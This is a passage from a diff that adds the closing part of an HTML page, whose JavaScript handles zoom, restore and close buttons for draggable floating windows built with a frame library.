++                animation: true,
++                animationDuration: 150,
++
++            });
++
++
++            frame.on('zoomButton', 'click', (_frame, evt) => {
++
++               _frame.extra.__restore_info = {
++                    org_left: _frame.getLeft(),
++                    org_top: _frame.getTop(),
++                    org_width: _frame.getWidth(),
++                    org_height: _frame.getHeight()
++                };
++
++                frame.setPosition(0, 0);
++                frame.setSize(window.innerWidth - 2, window.innerHeight - 2, true);
++
++                frame.hideFrameComponent('zoomButton');
++                frame.showFrameComponent('dezoomButton');
++
++                frame.setMovable(true);
++                frame.setResizable(true);
++
++
++            });
++
++            frame.on('dezoomButton', 'click', (_frame, evt) => {
++
++                  _frame.setPosition(_frame.extra.__restore_info.org_left, _frame.extra.__restore_info.org_top);
++
++                const force = true;
++                _frame.setSize(_frame.extra.__restore_info.org_width, _frame.extra.__restore_info.org_height, force);
++                frame.hideFrameComponent('dezoomButton');
++                frame.showFrameComponent('zoomButton');
++
++                frame.setMovable(true);
++                frame.setResizable(true);
++
++
++            });
++
++
++
++            frame.on('pageButton', 'click', (frame, evt) => {
++   	     frame.control.doHide({
++                callback: (frame, info) => {               
++                    frame.closeFrame();
++                }
++            });  });
++
++            frame.control.on('hid', (frame, info) => {
++                frame.closeFrame();
++            });
++
++
++
++
++            frames.push(frame);
++        }
++        frames[0].requestFocus();
++    }
++
++</script>
++
++</body>
++</html>
